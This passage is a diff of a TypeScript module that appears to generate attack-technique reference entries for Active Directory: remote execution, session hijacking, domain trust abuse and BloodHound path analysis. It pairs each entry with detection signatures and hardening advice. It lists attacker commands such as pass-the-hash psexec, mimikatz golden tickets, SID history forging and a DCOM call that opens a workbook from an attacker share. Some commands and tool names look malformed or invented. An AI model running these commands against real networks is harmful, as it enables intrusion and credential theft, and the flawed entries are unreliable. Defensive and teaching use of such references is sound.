+   713→      "Monitor for 'Debug Programs' privilege assignment"
+   714→    ],
+   715→    references: [
+   716→      "https://attack.mitre.org/techniques/T1003/",
+   717→      "https://docs.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credential-guard/credential-guard-how-it-works",
+   718→      "https://github.com/gentilkiwi/mimikatz/wiki/module-~-sekurlsa",
+   719→      "https://www.ired.team/offensive-security/credential-access-and-credential-dumping/dumping-clear-text-credentials-after-windows-81#dumping-lsass-passwords-as-plain-text-and-in-memory"
+   720→    ]
+   721→  };
+   722→}
+   723→
+   724→// ============================================================================
+   725→// REMOTE EXECUTION MODULE
+   726→// ============================================================================
+   727→
+   728→function generateRemoteExecResponse(targetInfo: any): AttackResponse {
+   729→  return {
+   730→    technique: "Remote Execution",
+   731→    mitreId: ["T1021.002", "T1021.003", "T1021.006", "T1047", "T1053.005", "T1569.002"],
+   732→    severity: "high",
+   733→    description: "Remote execution techniques allow attackers to run arbitrary code on target systems using various native Windows protocols and services.",
+   734→    prerequisites: [
+   735→      "Valid credentials (plaintext, hash, or ticket)",
+   736→      "Target service running (SMB, WinRM, WMI, etc.)",
+   737→      "Network connectivity to target",
+   738→      "Appropriate permissions on target system"
+   739→    ],
+   740→    steps: [
+   741→      {
+   742→        step: 1,
+   743→        name: "WMI/WinRM Execution",
+   744→        description: "Execute commands remotely via Windows Management Instrumentation",
+   745→        commands: [
+   746→          "# WMI via wmic (legacy)",
+   747→          "wmic /node:target /user:admin /password:pass process call create 'cmd.exe /c whoami'",
+   748→          "",
+   749→          "# WMI via PowerShell",
+   750→          "Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList 'cmd.exe' -ComputerName target -Credential $cred",
+   751→          "",
+   752→          "# WinRM (PowerShell Remoting)",
+   753→          "Enter-PSSession -ComputerName target -Credential $cred",
+   754→          "Invoke-Command -ComputerName target -ScriptBlock {whoami} -Credential $cred",
+   755→          "",
+   756→          "# WinRM with Evil-WinRM shell",
+   757→          "evil-winrm -i target -u admin -p password",
+   758→          "",
+   759→          "# Enable WinRM remotely (if not already enabled)",
+   760→          "winrm quickconfig -transport:http -force"
+   761→        ],
+   762→        tools: ["wmic", "PowerShell", "Evil-WinRM", "pywinrm", "Impacket wmiexec"],
+   763→        indicators: [
+   764→          "Event ID 5861: WMI Provider Host (WmiPrvSE) starting",
+   765→          "Event ID 5860: WMI permanent subscription creation",
+   766→          "WinRM connection events (Microsoft-WinRM/Operational)",
+   767→          "Process creation under WMI provider host"
+   768→        ]
+   769→      },
+   770→      {
+   771→        step: 2,
+   772→        name: "PsExec-style Execution",
+   773→        description: "Execute payload via SMB service creation (similar to Sysinternals PsExec)",
+   774→        commands: [
+   775→          "# Impacket psexec.py",
+   776→          "psexec.py corp.local/administrator:password@target",
+   777→          "psexec.py -hashes :ntlmhash corp.local/admin@target",
+   778→          "",
+   779→          "# PsExec with specific binary",
+   780→          "psexec.py @targets.txt -cmd 'C:\\payload.exe'",
+   781→          "",
+   782→          "# Pass-the-hash variant",
+   783→          "psexec.py -hashes AAD3B435B51404EE:hash domain/admin@target",
+   784→          "",
+   785→          "# SMBExec (semi-interactive)",
+   786→          "smbexec.py corp.local/admin:pass@target",
+   787→          "",
+   788→          "# No authentication required (if exploit exists)",
+   789→          "psexec.py -exploit eternalblue target"
+   790→        ],
+   791→        tools: ["Impacket psexec", "Impacket smbexec", "PsExec (Sysinternals)", "CrackMapExec"],
+   792→        indicators: [
+   793→          "Service installation events (Event ID 7045)",
+   794→          "Admin$ share access and file upload",
+   795→          "New service creation with suspicious command lines",
+   796→          "Named pipe connections (PSECSVC pattern)"
+   797→        ]
+   798→      },
+   799→      {
+   800→        step: 3,
+   801→        name: "Scheduled Task Creation",
+   802→        description: "Create and execute tasks via Task Scheduler service",
+   803→        commands: [
+   804→          "# schtasks (native Windows)",
+   805→          "schtasks /create /s target /u admin /p password /tn 'SystemUpdate' /tr 'cmd.exe /c payload' /sc once /st 00:00",
+   806→          "schtasks /run /s target /tn 'SystemUpdate'",
+   807→          "",
+   808→          "# Remove evidence",
+   809→          "schtasks /delete /s target /tn 'SystemUpdate' /f",
+   810→          "",
+   811→          "# PowerShell ScheduledTask",
+   812→          "$action = New-ScheduledTaskAction -Execute 'cmd.exe' -Argument '/c whoami > c:\\out.txt'",
+   813→          "$principal = New-ScheduledTaskPrincipal -UserId SYSTEM -LogonType ServiceAccount",
+   814→          "Register-ScheduledTask -TaskName 'Update' -Action $action -Principal $principal -ComputerName target",
+   815→          "",
+   816→          "# Impacket atexec",
+   817→          "atexec.py corp.local/admin:pass@target 'whoami'"
+   818→        ],
+   819→        tools: ["schtasks", "PowerShell", "Impacket atexec", "task scheduler COM API"],
+   820→        indicators: [
+   821→          "Event ID 4698: Scheduled task created",
+   822→          "Event ID 4699: Scheduled task deleted",
+   823→          "Event ID 4702: Scheduled task modified",
+   824→          "Tasks created by non-administrators",
+   825→          "One-time tasks executing immediately after creation"
+   826→        ]
+   827→      },
+   828→      {
+   829→        step: 4,
+   830→        name: "DCOM Execution",
+   831→        description: "Leverage Distributed Component Object Model for remote code execution",
+   832→        commands: [
+   833→          "# MMC20 Application DCOM",
+   834→          "[System.Activator]::CreateInstance([type]::GetTypeFromProgID('MMC20.Application', 'target')).Document.ActiveView.ExecuteShellCommand('cmd.exe', $null, '/c whoami', '')",
+   835→          "",
+   836→          "# ShellBrowser DCOM",
+   837→          "$com = [System.Activator]::CreateInstance([type]::GetTypeFromProgID('ShellBrowser', 'target'))",
+   838→          "$com.ExecuteShellCommand('cmd.exe')",
+   839→          "",
+   840→          "# Excel DCOM (fileless execution)",
+   841→          "$excel = [Type]::GetTypeFromProgID('Excel.Application', 'target')",
+   842→          "$obj = [System.Activator]::CreateInstance($excel)",
+   843→          "$obj.DisplayAlerts = $true",
+   844→          "$obj.Workbooks.Open('\\\\attacker\\share\\macro.xlsx')",
+   845→          "",
+   846→          "# ShellWindows DCOM",
+   847→          "$com = [System.Activator]::CreateInstance([type]::GetTypeFromCLSID('9BA05972-F6A8-11CF-A442-00AA00A30930'), 'target')"
+   848→        ],
+   849→        tools: ["PowerShell", "COM objects", "dcomexec (Impacket)"],
+   850→        indicators: [
+   851→          "DCOM activation events (Microsoft-Windows-DistributedCOM)",
+   852→          "Network connections to RPC endpoints (135, high ports)",
+   853→          "Unusual DCOM object instantiation from remote systems",
+   854→          "Excel/Word processes spawning command shells"
+   855→        ]
+   856→      },
+   857→      {
+   858→        step: 5,
+   859→        name: "PowerShell Remoting",
+   860→        description: "Use PowerShell remoting capabilities for persistent access",
+   861→        commands: [
+   862→          "# Basic PSRemoting session",
+   863→          "Enter-PSSession -ComputerName target -Credential $cred",
+   864→          "",
+   865→          "# One-liner execution",
+   866→          "Invoke-Command -ComputerName target -ScriptBlock {Get-Process} -Credential $cred",
+   867→          "",
+   868→          "# Hidden PSRemoting (no new window)",
+   869→          "$session = New-PSSession -ComputerName target -Credential $cred",
+   870→          "Invoke-Command -Session $session -ScriptBlock {hidden_command}",
+   871→          "",
+   872→          "# Base64 encoded command (evade logging)",
+   873→          "$encoded = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes('whoami'))",
+   874→          "powershell -enc $encoded",
+   875→          "",
+   876→          "# PSRemoting over SSH (newer versions)",
+   877→          "Enter-PSSession -HostName target -UserName admin -SSHTransport"
+   878→        ],
+   879→        tools: ["PowerShell", "PSSession", "WinRM"],
+   880→        indicators: [
+   881→          "Event ID 4103: PowerShell pipeline execution",
+   882→          "Event ID 4104: Script block logging (if enabled)",
+   883→          "WinRM HTTP/S requests",
+   884→          "Base64 encoded PowerShell commands",
+   885→          "PSRemoting session creation events"
+   886→        ]
+   887→      }
+   888→    ],
+   889→    detectionSignatures: [
+   890→      "Event ID 7045: New service installation (PSEXSVC pattern)",
+   891→      "Event ID 4624: Network logon with admin credentials (Type 3, 10)",
+   892→      "Event ID 4698: Scheduled task creation with suspicious Command argument",
+   893→      "Event ID 1 (Sysmon): Process creation with network command line",
+   894→      "Event ID 3 (Sysmon): Network connection to SMB (445), WinRM (5985/5986), RPC (135)",
+   895→      "Event ID 12/13/14 (Sysmon): Registry changes enabling remote services",
+   896→      "WMI Event Subscription creation (Event ID 5861)",
+   897→      "DCOM activation from unexpected source IPs",
+   898→      "Named pipe creation matching known tool patterns",
+   899→      "PowerShell script block logs showing encoded commands"
+   900→    ],
+   901→    preventionRecommendations: [
+   902→      "Disable WMI and WinRM on workstations where not required",
+   903→      "Require administrative approval for WinRM configuration",
+   904→      "Implement constrained language mode for PowerShell",
+   905→      "Enable PowerShell logging (Script Block, Module, Transcription)",
+   906→      "Restrict who can create scheduled tasks via GPO",
+   907→      "Implement LAPS for unique local admin passwords",
+   908→      "Segment networks to limit RPC/WMI reachability",
+   909→      "Enable Windows Firewall and block unnecessary RPC ports",
+   910→      "Monitor for DCOM activation from non-management systems",
+   911→      "Deploy EDR with behavioral detection for process chains",
+   912→      "Use Privileged Access Workstations for admin tasks",
+   913→      "Implement just-enough-access (JEA) for PowerShell remoting"
+   914→    ],
+   915→    references: [
+   916→      "https://attack.mitre.org/techniques/T1021/",
+   917→      "https://attack.mitre.org/techniques/T1047/",
+   918→      "https://attack.mitre.org/techniques/T1053/005/",
+   919→      "https://docs.microsoft.com/en-us/powershell/scripting/learn/remoting/pssh-remoting?view=powershell-7.2"
+   920→    ]
+   921→  };
+   922→}
+   923→
+   924→// ============================================================================
+   925→// SESSION HIJACKING MODULE
+   926→// ============================================================================
+   927→
+   928→function generateSessionHijackResponse(targetInfo: any): AttackResponse {
+   929→  return {
+   930→    technique: "Session Hijacking",
+   931→    mitreId: ["T1539", "T1550.003", "T1134.001", "T1134.002"],
+   932→    severity: "critical",
+   933→    description: "Session hijacking involves taking over existing authenticated sessions or tokens to gain unauthorized access without valid credentials.",
+   934→    prerequisites: [
+   935→      "Local Administrator or SYSTEM access",
+   936→      "Existing active sessions to hijack",
+   937→      "Ability to inject code or manipulate tokens",
+   938→      "Debug privileges for token manipulation"
+   939→    ],
+   940→    steps: [
+   941→      {
+   942→        step: 1,
+   943→        name: "Token Impersonation",
+   944→        description: "Steal and impersonate access tokens from other logged-on users",
+   945→        commands: [
+   946→          "# Enumerate available tokens",
+   947→          "mimikatz # token::list",
+   948→          "",
+   949→          "# Impersonate specific token",
+   950→          "mimikatz # token:elevate /user:corp\\admin",
+   951→          "mimikatz # token:run /cmd",
+   952→          "",
+   953→          "# Token manipulation with Incognito (old but effective)",
+   954→          "incognito.exe list_tokens -u",
+   955→          "incognito.exe execute -c 'DOMAIN\\Admin' cmd.exe",
+   956→          "",
+   957→          "# Potato family attacks (local privilege escalation)",
+   958→          "JuicyPotato.exe -l 1337 -p cmd.exe -t * -c {guid}",
+   959→          "SweetPotato.exe -p cmd.exe",
+   960→          "PrintSpoofer.exe -i -c cmd.exe"
+   961→        ],
+   962→        tools: ["mimikatz", "Incognito", "JuicyPotato", "SweetPotato", "PrintSpoofer", "GodPotato"],
+   963→        indicators: [
+   964→          "Token duplication API calls from unusual processes",
+   965→          "Process creation with unexpected parent",
+   966→          "COM object instantiation for privilege escalation"
+   967→        ]
+   968→      },
+   969→      {
+   970→        step: 2,
+   971→        name: "Session Stealing",
+   972→        description: "Take over existing interactive sessions (RDP, console)",
+   973→        commands: [
+   974→          "# Enumerate logged on users",
+   975→          "qwinsta /server:target",
+   976→          "query user /server:target",
+   977→          "",
+   978→          "# Steal RDP session (requires System)",
+   979→          "# Method 1: tscon.exe (no password prompt)",
+   980→          "tscon.exe <SESSION_ID> /dest:<YOUR_SESSION>",
+   981→          "",
+   982→          "# Method 2: Create fake RDP service",
+   983→          "sc.exe create tsvc binpath= 'cmd.exe /k tscon <ID> /dest:rdp-tcp#<ID>'",
+   984→          "sc.exe start tsvc",
+   985→          "",
+   986→          "# Steal session remotely",
+   987→          "sess_hijack.py domain/user:pass@target <session_id>"
+   988→        ],
+   989→        tools: ["tscon", "qwinsta", "query", "RDP session scripts", "CrowdStrike RDP interceptor"],
+   990→        indicators: [
+   991→          "Event ID 21: Remote Desktop Services login (Local)",
+   992→          "tscon.exe execution by non-system accounts",
+   993→          "Session reconnect from different client name",
+   994→          "RDP session disconnection followed by immediate reconnection"
+   995→        ]
+   996→      },
+   997→      {
+   998→        step: 3,
+   999→        name: "RDP Session Hijacking",
+  1000→        description: "Hijack active Remote Desktop Protocol sessions",
+  1001→        commands: [
+  1002→          "# Check for vulnerable RDP configurations",
+  1003→          "reg query HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server /v fDenyTSConnections",
+  1004→          "",
+  1005→          "# Enable RDP if disabled (stealthy method)",
+  1006→          "reg add \\\\target\\HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server /v fDenyTSConnections /t REG_DWORD /d 0",
+  1007→          "",
+  1008→          "# Connect to disconnected session",
+  1009→          "mstsc /v:target /admin",
+  1010→          "",
+  1011→          "# Use FreeRDP for scripting",
+  1012→          "xfreerdp /v:target /u:admin /p:pass +auto-reconnect",
+  1013→          "",
+  1014→          "# Session gateway/hopping",
+  1015→          "ssh -L 3389:internal-target:3389 jumpbox",
+  1016→          "mstsc /v:localhost:3389"
+  1017→        ],
+  1018→        tools: ["mstsc", "xfreerdp", "rdesktop", "FreeRDP", "Crowdstrike RDP"],
+  1019→        indicators: [
+  1020→          "Multiple concurrent RDP sessions for same user",
+  1021→          "RDP connections from unusual source IPs",
+  1022→          "RDP to RDP hopping patterns",
+  1023→          "Session ID reuse or transfer"
+  1024→        ]
+  1025→      },
+  1026→      {
+  1027→        step: 4,
+  1028→        name: "Named Pipe Impersonation",
+  1029→        description: "Abuse named pipes for token theft during RPC communication",
+  1030→        commands: [
+  1031→          "# Create malicious named pipe server",
+  1032→          "// Pseudo-code for pipe server that captures tokens",
+  1033→          "CreateNamedPipe('\\\\.\\pipe\\svcctl');",
+  1034→          "ConnectNamedPipe();",
+  1035→          "ImpersonateNamedPipeClient();",
+  1036→          "",
+  1037→          "# Example: Print Spooler abuse",
+  1038→          "PrintSpoofer.exe -i -c cmd.exe",
+  1039→          "",
+  1040→          "# PetiPotato (named pipe + DCOM)",
+  1041→          "PetiPotato.exe -c cmd.exe"
+  1042→        ],
+  1043→        tools: ["PrintSpoofer", "PetiPotato", "custom pipe servers"],
+  1044→        indicators: [
+  1045→          "Named pipe creation by non-service processes",
+  1046→          "RPC connections to locally-created named pipes",
+  1047→          "Spooler service interaction from user processes"
+  1048→        ]
+  1049→      },
+  1050→      {
+  1051→        step: 5,
+  1052→        name: "Thread Impersonation",
+  1053→        description: "Impersonate security context of threads in other processes",
+  1054→        commands: [
+  1055→          "# Open process token",
+  1056→          "OpenProcessToken(process, TOKEN_ALL_ACCESS, &token);",
+  1057→          "",
+  1058→          "# Duplicate token for impersonation",
+  1059→          "DuplicateToken(token, SecurityImpersonation, &dup_token);",
+  1060→          "",
+  1061→          "# Set thread token",
+  1062→          "SetThreadToken(NULL, dup_token);",
+  1063→          "",
+  1064→          "# Execute with stolen identity",
+  1065→          "CreateProcessWithTokenW(...)"
+  1066→        ],
+  1067→        tools: ["Custom executables", "Cobalt Strike token utilities", "Metasploit incognito"],
+  1068→        indicators: [
+  1069→          "Thread token manipulation API calls",
+  1070→          "Process creation with duplicated tokens",
+  1071→          "Cross-process token handles"
+  1072→        ]
+  1073→      }
+  1074→    ],
+  1075→    detectionSignatures: [
+  1076→      "Event ID 4624: Logon Type 10 (Remote Interactive) anomalies",
+  1077→      "Event ID 4624: Logon Type 5 (Service) followed by interactive actions",
+  1078→      "Event ID 21: Local RDP session reconnect (tscon indicator)",
+  1079→      "Event ID 22: Shell start notification (listener started)",
+  1080→      "Event ID 23: Shell successful termination",
+  1081→      "Event id 24: Session reconnect (different client name)",
+  1082→      "Event ID 25: Reconnection failure (brute force indicator)",
+  1083→      "Process creation: tscon.exe with arguments pointing to session IDs",
+  1084→      "Named pipe creation patterns matching known exploitation tools",
+  1085→      "Token duplication from low-privilege to high-privilege contexts"
+  1086→    ],
+  1087→    preventionRecommendations: [
+  1088→      "Patch known privilege escalation vulnerabilities promptly",
+  1089→      "Enable User Account Control (UAC) - don't run as admin routinely",
+  1090→      "Restrict who can log on through RDP (via GPO)",
+  1091→      "Enable Restricted Admin mode for RDP where possible",
+  1092→      "Implement Network Level Authentication (NLA) for RDP",
+  1093→      "Monitor and limit interactive logons to critical systems",
+  1094→      "Disable unused services (Print Spooler if not needed)",
+  1095→      "Apply vendor-specific mitigations (e.g., Microsoft CVE patches)",
+  1096→      "Use Endpoint Detection with token manipulation detection",
+  1097→      "Implement Privileged Access Workstations (PAWs)",
+  1098→      "Enable Credential Guard to protect tokens from theft",
+  1099→      "Limit service account privileges and exposure surface"
+  1100→    ],
+  1101→    references: [
+  1102→      "https://attack.mitre.org/techniques/T1539/",
+  1103→      "https://attack.mitre.org/techniques/T1134/",
+  1104→      "https://github.com/antonioCoco/RDPassSpray",
+  1105→      "https://foxglovesecurity.com/2017/08/25/abusing-token-rights-on-windows/"
+  1106→    ]
+  1107→  };
+  1108→}
+  1109→
+  1110→// ============================================================================
+  1111→// DOMAIN TRUST ABUSE MODULE
+  1112→// ============================================================================
+  1113→
+  1114→function generateDomainTrustResponse(): AttackResponse {
+  1115→  return {
+  1116→    technique: "Domain Trust Abuse",
+  1117→    mitreId: ["T1482", "T1069.002", "T1644"],
+  1118→    severity: "critical",
+  1119→    description: "Domain trust abuse involves exploiting trust relationships between domains or forests to expand access beyond the initially compromised environment.",
+  1120→    prerequisites: [
+  1121→      "Compromised account in one domain",
+  1122→      "Understanding of trust architecture",
+  1123→      "Valid credentials with cross-trust access",
+  1124→      "Mapping of trust relationships"
+  1125→    ],
+  1126→    steps: [
+  1127→      {
+  1128→        step: 1,
+  1129→        name: "Trust Mapping",
+  1130→        description: "Enumerate and map all domain/forest trust relationships",
+  1131→        commands: [
+  1132→          "# Using PowerView",
+  1133→          "Get-DomainTrustMapping",
+  1134→          "Get-DomainTrust | FL Source, Target, TrustType, TrustDirection, Transitive",
+  1135→          "",
+  1136→          "# Using .NET classes",
+  1137→          "[System.DirectoryServices.ActiveDirectory.Forest]::GetCurrentForest().GetAllTrustRelationships()",
+  1138→          "",
+  1139→          "# Using ldapsearch",
+  1140→          "ldapsearch -x -H ldap://dc01 -b '' -s base '(objectclass=*)' trustedDomain",
+  1141→          "",
+  1142→          "# Native tools",
+  1143→          "nltest /domain_trusts /all_trusts /v:/netdom trust /domain:corp.local",
+  1144→          "",
+  1145→          "# Powerview forest mapping",
+  1146→          "Get-ForestDomain | Get-DomainTrust | Export-Csv trusts.csv"
+  1147→        ],
+  1148→        tools: ["PowerView", "ldapsearch", "nltest", "netdom", "ADSI Explorer", "BloodHound"],
+  1149→        indicators: [
+  1150→          "Extensive trust relationship queries",
+  1151→          "Enumeration of foreign security principals",
+  1152→          "Cross-domain LDAP queries from unusual sources"
+  1153→        ]
+  1154→      },
+  1155→      {
+  1156→        step: 2,
+  1157→        name: "Cross-Forest Trust Abuse",
+  1158→        description: "Exploit forest-level trust for inter-forest lateral movement",
+  1159→        commands: [
+  1160→          "# Identify trust type and direction",
+  1161→          "# Two-way transitive (forest trust) - most dangerous",
+  1162→          "# One-way external (selective authentication)",
+  1163→          "",
+  1164→          "# If selective authentication - identify allowed systems",
+  1165→          "Get-DomainComputer -AllowedToAct | Select Name",
+  1166→          "Get-DomainOU -AllowedToAct | Select Name",
+  1167→          "",
+  1168→          "# Request cross-forest TGT",
+  1169→          "Rubeus.exe asktgt /domain:trusted.corp /user:crossuser /password:pass /trust:corp.local /ptt",
+  1170→          "",
+  1171→          "# Cross-forest golden ticket (if KRBTGT compromised)",
+  1172→          "kerberos::golden /user:admin /domain:trusted.corp /sid:trusted-sid /krbtgt:trusted-krbtgt /sids:corp-sid-519 /ptt"
+  1173→        ],
+  1174→        tools: ["Rubeus", "mimikatz", "PowerView", "Impacket"],
+  1175→        indicators: [
+  1176→          "Cross-forest TGT requests",
+  1177→          "Foreign SIDs in authorization tickets",
+  1178→          "Inter-domain authentication anomalies"
+  1179→        ]
+  1180→      },
+  1181→      {
+  1182→        step: 3,
+  1183→        name: "SID History Abuse",
+  1184→        description: "Abuse SID History attribute for inter-trust privilege escalation",
+  1185→        commands: [
+  1186→          "# Identify accounts with interesting SID history",
+  1187→          "Get-DomainUser -SIDHistory | Select Name, SIDHistory",
+  1188→          "",
+  1189→          "# Forge SID history (if we can modify attributes)",
+  1190→          "# Add Enterprise Admins SID to our SIDHistory",
+  1191→          "Set-DomainUser -Identity user -SIDHistory 'S-1-5-21-x-519'",
+  1192→          "",
+  1193→          "# After adding SID history, access trusted domain",
+  1194→          "ls \\\\dc02.trusted.corp\\admin$",
+  1195→          "",
+  1196→          "# Mimikatz golden ticket with SID history",
+  1197→          "kerberos::golden /user:attacker /domain:corp.local /sid:corp-sid /sids:trusted-sid-519 /krbtgt:hash /ptt"
+  1198→        ],
+  1199→        tools: ["mimikatz", "PowerView", "Active Directory PowerShell", "LDAP modify"],
+  1200→        indicators: [
+  1201→          "Modification of SIDHistory attribute (Event 5136)",
+  1202→          "Accounts gaining SIDHistory they shouldn't have",
+  1203→          "Cross-domain access using SIDHistory privileges"
+  1204→        ]
+  1205→      },
+  1206→      {
+  1207→        step: 4,
+  1208→        name: "ForeignSecurityPrincipal Manipulation",
+  1209→        description: "Manipulate foreign security principals in trust relationships",
+  1210→        commands: [
+  1211→          "# Enumerate ForeignSecurityPrincipals",
+  1212→          "Get-DomainForeignSecurityPrincipal | Select Name, ObjectClass",
+  1213→          "",
+  1214→          "# Map FSP to source principal",
+  1215→          "([byte[]]($fsp.Name.Split('-')) | ForEach-Object '{0:X2}' -f $_) -join ':'",
+  1216→          "",
+  1217→          "# Add foreign group membership",
+  1218→          "Add-DomainGroupMember -Identity 'Enterprise Admins' -Members 'CORP\\Attacker'",
+  1219→          "",
+  1220→          "# Abusing MSSQL linked servers across trusts",
+  1221→          "SELECT * FROM OPENDATASOURCE('SQLOLEDB','Data Source=trusted-sql;Integrated Security=SSPI').master.sys.server_principals"
+  1222→        ],
+  1223→        tools: ["PowerView", "SQL Server Management Studio", "ldapmodify", "ADSI Edit"],
+  1224→        indicators: [
+  1225→          "Changes to ForeignSecurityPrincipal container",
+  1226→          "Cross-domain group membership changes",
+  1227→          "Unusual SQL linked server queries"
+  1228→        ]
+  1229→      },
+  1230→      {
+  1231→        step: 5,
+  1232→        name: "Trust Ticket Manipulation",
+  1233→        description: "Forge or manipulate inter-realm trust tickets",
+  1234→        commands: [
+  1235→          "# Inter-realm TGT (inter-realm trust key required)",
+  1236→          "mimikatz # lsadump::trust /patch",
+  1237→          "mimikatz # lsadump::lsa /inject /name:trusted.corp",
+  1238→          "",
+  1239→          "# Forge inter-realm trust ticket",
+  1240→          "kerberos::golden /user:admin /domain:corp.local /sid:corp-sid /rc4:trust-key /service:krbtgt/trusted.corp /target:trusted.corp /targetnetbios:TRUSTED /ptt",
+  1241→          "",
+  1242→          "# Query trust authentication info",
+  1243→          "nltest /server:dc01 /domain_trusts /all_trusts /v /Direct"
+  1244→        ],
+  1245→        tools: ["mimikatz", "Rubeus", "nltest", "LsaDump"],
+  1246→        indicators: [
+  1247→          "Inter-realm TGT requests with unusual properties",
+  1248→          "Trust key extraction attempts",
+  1249→          "Cross-realm authentication failures"
+  1250→        ]
+  1251→      }
+  1252→    ],
+  1253→    detectionSignatures: [
+  1254→      "Event ID 5136: Directory Service Changes (monitor SIDHistory modifications)",
+  1255→      "Event ID 4768/4769: Cross-domain Kerberos ticket requests",
+  1256→      "Event ID 4765: TGT validation failure (possible forgery attempt)",
+  1257→      "Event ID 4897: Cross-forest resolution of security identifiers",
+  1258→      "Event ID 4898: Selection of full forest mode",
+  1259→      "LDAP modifications to ForeignSecurityPrincipals container",
+  1260→      "Trust account password changes (should be rare)",
+  1261→      "Authentication using inter-realm trust tickets",
+  1262→      "SID Filtering bypass attempts",
+  1263→      "Unusual DCR (Data Collection Rule) patterns across trusts"
+  1264→    ],
+  1265→    preventionRecommendations: [
+  1266→      "Implement SID Filtering on all external trusts (enabled by default)",
+  1267→      "Use Selective Authentication for external trusts (require explicit approval)",
+  1268→      "Implement Protected Users group for sensitive accounts",
+  1269→      "Monitor trust account password changes",
+  1270→      "Limit trust relationships to absolute minimum necessary",
+  1271→      "Implement PAM (Privileged Access Management) for cross-domain admin",
+  1272→      "Deploy cross-forest audit collection (forward events between forests)",
+  1273→      "Regularly review ForeignSecurityPrincipal memberships",
+  1274→      "Implement tiered administration (Tier 0, 1, 2 isolation)",
+  1275→      "Use Azure AD Connect with restricted credentials",
+  1276→      "Consider removing legacy trusts during migration projects"
+  1277→    ],
+  1278→    references: [
+  1279→      "https://attack.mitre.org/techniques/T1482/",
+  1280→      "https://adsecurity.org/?p=2716",
+  1281→      "https://shenaniganslabs.io/2019/01/28/WineX.html",
+  1282→      "https://docs.microsoft.com/en-us/troubleshoot/windows-server/identity/security-identifiers-in-trusts"
+  1283→    ]
+  1284→  };
+  1285→}
+  1286→
+  1287→// ============================================================================
+  1288→// BLOODHOUND DATA MODULE
+  1289→// ============================================================================
+  1290→
+  1291→function generateBloodhoundPathsResponse(): AttackResponse {
+  1292→  return {
+  1293→    technique: "BloodHound Path Analysis",
+  1294→    mitreId: ["T1087.002", "T1069.002", "T1482", "T1021.002"],
+  1295→    severity: "high",
+  1296→    description: "BloodHound uses graph theory to identify attack paths in Active Directory, revealing shortest paths to Domain Admin and identifying misconfigurations that enable privilege escalation.",
+  1297→    prerequisites: [
+  1298→      "Valid domain credentials (any user works for basic collection)",
+  1299→      "BloodHound collector (SharpHound, AzureHound, or BH)",
+  1300→      "BloodHound GUI or CLI for analysis",
+  1301→      "Neo4j database for data storage"
+  1302→    ],
+  1303→    steps: [
+  1304→      {
+  1305→        step: 1,
+  1306→        name: "Data Collection",
+  1307→        description: "Collect Active Directory data for BloodHound analysis",
+  1308→        commands: [
+  1309→          "# SharpHound (current standard)",
+  1310→          "SharpHound.exe --CollectionMethods All --ExcludeDCMC --outputdirectory C:\\temp",
+  1311→          "",
+  1312→          "# Specific collection methods",
+  1313→          "SharpHound.exe --CollectionMethods Session,ACL,Trusts,ObjectProps,Group,LocalGroup,SPNTargets",
+  1314→          "",
+  1315→          "# Stealthier collection (lower detection)",
+  1316→          "SharpHound.exe --CollectionMethods Default --Stealth --Jitter 20",
+  1317→          "",
+  1318→          "# AzureHound for hybrid environments",
+  1319→          "AzureHound.exe -t tenant.onmicrosoft.com -o azure.json",
+  1320→          "",
+  1321→          "# BloodHound Python (newer version)",
+  1322→          "bloodhound-python -d corp.local -u user -p pass -ns dc01 --collectionmethods Session,Trusts,Acl,Group,LocalAdmin,LoggedOn,ObjectProps,SPN,Container"
+  1323→        ],
+  1324→        tools: ["SharpHound", "AzureHound", "bloodhound-python", "Pinchy"],
+  1325→        indicators: [
+  1326→          "Large number of LDAP queries in short timeframe",
+  1327→          "SAM-R and LDAP enumeration from unusual hosts",
+  1328→          "NetSessionEnum API calls to multiple computers"
+  1329→        ]
+  1330→      },
+  1331→      {
+  1332→        step: 2,
+  1333→        name: "ACL Abuse Path Identification",
+  1334→        description: "Identify misconfigured ACLs that enable privilege escalation",
+  1335→        commands: [
+  1336→          "# Find objects with GenericAll on high-value targets",
+  1337→          "# In BloodHound: Node Info -> ACLs -> Analyze",
+  1338→          "",
+  1339→          "# PowerView equivalents",
+  1340→          "Get-DomainObjectAcl -ResolveGUIDs | Where {$_.ObjectTypeName -eq 'Domain'}",
+  1341→          "",
+  1342→          "# Find WriteDACL, WriteOwner, GenericAll, WriteProperty",
+  1343→          "Get-DomainUser -AdminCount | Get-ObjectAcl | Where {$_.ActiveDirectoryRights -match 'GenericAll|Write'}",
+  1344→          "",
+  1345→          "# Find ForceChangePassword rights",
+  1346→          "Get-DomainUser -Identity target_user | Get-ObjectAcl | Where {$_.ActiveDirectoryRights -like '*Change Password*'}"
+  1347→        ],
+  1348→        tools: ["BloodHound GUI", "PowerView", "Cypher queries", "BloodHound CLI"],
+  1349→        indicators: [
+  1350→          "N/A - Analysis is typically done offline"
+  1351→        ]
+  1352→      },
+  1353→      {
+  1354→        step: 3,
+  1355→        name: "Shortest Path to Domain Admin",
+  1356→        description: "Find quickest route from current position to Domain Admin equivalence",
+  1357→        commands: [
+  1358→          "# BloodHound Cypher query for shortest path",
+  1359→          "MATCH path = shortestPath((u:User {name:'CORP\\USER'})-[*1..]->(g:Group {name:'DOMAIN ADMINS@CORP.LOCAL'})) RETURN path",
+  1360→          "",
+  1361→          "# Find all attack paths",
+  1362→          "MATCH (u:User {name:'CORP\\USER'}), p=(u)-[r*1..]->(g:Group {name:'DOMAIN ADMINS@CORP.LOCAL'}) RETURN p",
+  1363→          "",
+  1364→          "# Paths from compromised computer",
+  1365→          "MATCH (c:Computer {name:'WORKSTATION.CORP.LOCAL'}), p=(c)-[r*1..]->(g:Group {name:'DOMAIN ADMINS@CORP.LOCAL'}) RETURN p",
+  1366→          "",
+  1367→          "# BloodHound GUI: Shortest Path to Domain Admin feature"
+  1368→        ],
+  1369→        tools: ["BloodHound GUI", "Neo4j Browser", "BloodHound CLI"],
+  1370→        indicators: [
+  1371→          "N/A - Analysis activity"
+  1372→        ]
+  1373→      },
+  1374→      {
+  1375→        step: 4,
+  1376→        name: "DCSync Rights Identification",
+  1377→        description: "Identify principals with DCSync replication permissions",
+  1378→        commands: [
+  1379→          "# BloodHound query for DCSync rights",
+  1380→          "MATCH (n)-[:MemberOf*1..]->(g:Group) WHERE g.objectid ENDS WITH '-516' OR g.objectid ENDS WITH '-519' OR g.objectid ENDS WITH '-512' MATCH p=(n)-[:DCSync]->(d:Domain) RETURN p",
